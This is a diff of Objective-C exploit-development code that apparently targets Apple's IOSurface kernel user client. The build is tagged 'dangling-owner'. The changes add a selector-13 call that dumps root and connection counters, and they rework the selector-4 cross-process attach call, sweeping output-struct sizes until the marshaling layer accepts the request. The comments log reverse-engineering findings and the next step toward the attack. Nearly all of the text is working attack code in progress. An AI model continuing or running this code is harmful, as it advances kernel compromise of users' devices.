@@ -82,7 +82,7 @@ typedef void (*p199_rel_t)(CFTypeRef);
 typedef void (*p199_ucv_t)(CFTypeRef);
 typedef int  (*p199_ucg_t)(CFTypeRef);
 
-#define P199_BUILD      @"p199-dangling-owner-v5b-msglayout"
+#define P199_BUILD      @"p199-dangling-owner-v6-attachout58"
 #define P199_N_DANGLE   8
 #define P199_CHURN      64
 
@@ -308,24 +308,54 @@ static CFTypeRef p199_mk_surf(void) {
     CFTypeRef s = p199_mk_surf();
     uint32_t sid = s ? sGetID(s) : 0;
     O([NSString stringWithFormat:@"[surf] %@ sid=%u", s ? @"ok" : @"fail", sid]);
+    /* v6: sel-13 = get root/UC stats — PROVEN zero-input, out struct 0x28:
+       copies root+0xac..0xc8 (root counters) + UC+0x126&1. Free decode of
+       which root/counters OUR connection sees. */
+    {
+        uint8_t st[0x28];
+        memset(st, 0, sizeof st);
+        size_t stN = sizeof st;
+        uint32_t sN = 0;
+        kern_return_t k13 = sMethod ? sMethod(conn, 13, NULL, 0, NULL, 0, NULL, &sN, st, &stN)
+                                    : (kern_return_t)0xe00002c7;
+        NSMutableString *hx = [NSMutableString string];
+        for (size_t i = 0; i < stN && i < 0x28; i++) [hx appendFormat:@"%02x", st[i]];
+        O([NSString stringWithFormat:@"[A] sel-13 stats -> kr=%#x (%zu bytes: %@)",
+           (unsigned)k13, stN, hx.length ? hx : @"(none)"]);
+    }
     /* v5: THE ATTACH (RE Q2 — IOSURFACE_UC_SELECTOR_TABLE_24C65.md) — sel-4
        is the cross-process attach path: sync IOConnectCallMethod(conn, 4,
        scalar {sid}) constructs the IOSurfaceClient in OUR connection's
        clients[] (the notifyOne validation index, the v4 no-message decode's
        gate B) and pins the surface. The client-info struct it returns
-       includes the recorded userland VA — log it. */
+       includes the recorded userland VA — log it.
+       v6 FIX (the v5b tap decode): the table's PROVEN input-form column says
+       sel-4's REQUIRED struct-out is 0x58 bytes (entry dword cap 0xc68) —
+       v5b passed only 0x40 => kIOReturnBadArgument (0xe00002c2) from the
+       MARSHALING layer before the handler ran (all-zero out struct; sel-15
+       then 2c2'd on its own not-attached precondition). Same bug class as
+       the sel-17 asyncRef discovery: the marshaling layer enforces the
+       table dwords. Sweep the out size if 0x58 is refused. */
     uint64_t cin[1] = { sid };
-    uint64_t cout[8] = {0};
-    uint32_t coutN = 8;
-    uint8_t cinfo[64] = {0};
-    size_t cinfoN = sizeof cinfo;
-    kern_return_t kr4 = sMethod ? sMethod(conn, 4, cin, 1, NULL, 0, cout, &coutN, cinfo, &cinfoN)
-                                : (kern_return_t)0xe00002c7;
-    {
+    uint8_t cinfo[0xc68];
+    memset(cinfo, 0, sizeof cinfo);
+    kern_return_t kr4 = (kern_return_t)0xe00002c7;
+    size_t ok_size = 0;
+    for (size_t try_ = 0x58; try_ <= 0xc68 && kr4 != KERN_SUCCESS; try_ = (try_ == 0x58) ? 0xc68 : 0xc69) {
+        size_t cinfoN = try_;
+        uint32_t coutN = 0;
+        kr4 = sMethod ? sMethod(conn, 4, cin, 1, NULL, 0, NULL, &coutN, cinfo, &cinfoN)
+                      : (kern_return_t)0xe00002c7;
+        if (kr4 == KERN_SUCCESS) ok_size = try_;
+        O([NSString stringWithFormat:@"[A] sel-4 attach {sid=%u} outsize %#zx -> kr=%#x", sid, try_, (unsigned)kr4]);
+    }
+    if (kr4 == KERN_SUCCESS) {
         NSMutableString *hex = [NSMutableString string];
-        for (size_t i = 0; i < cinfoN && i < 32; i++) [hex appendFormat:@"%02x", cinfo[i]];
-        O([NSString stringWithFormat:@"[A] sel-4 attach {sid=%u} -> kr=%#x (client-info %zu bytes: %@)",
-           sid, (unsigned)kr4, cinfoN, hex.length ? hex : @"(none)"]);
+        for (size_t i = 0; i < ok_size && i < 0x40; i++) [hex appendFormat:@"%02x", cinfo[i]];
+        O([NSString stringWithFormat:@"[A] ATTACHED (client-info %zu bytes, first 0x40: %@)", ok_size,
+           hex.length ? hex : @"(none)"]);
+    } else {
+        O(@"[A] sel-4 attach refused at BOTH out sizes — next decode: entitlement gate or root mismatch");
     }
     mach_port_t wp = p199_wake();
     /* v3: UNIQUE DUP KEY per registration (in[1] is the dup key per the
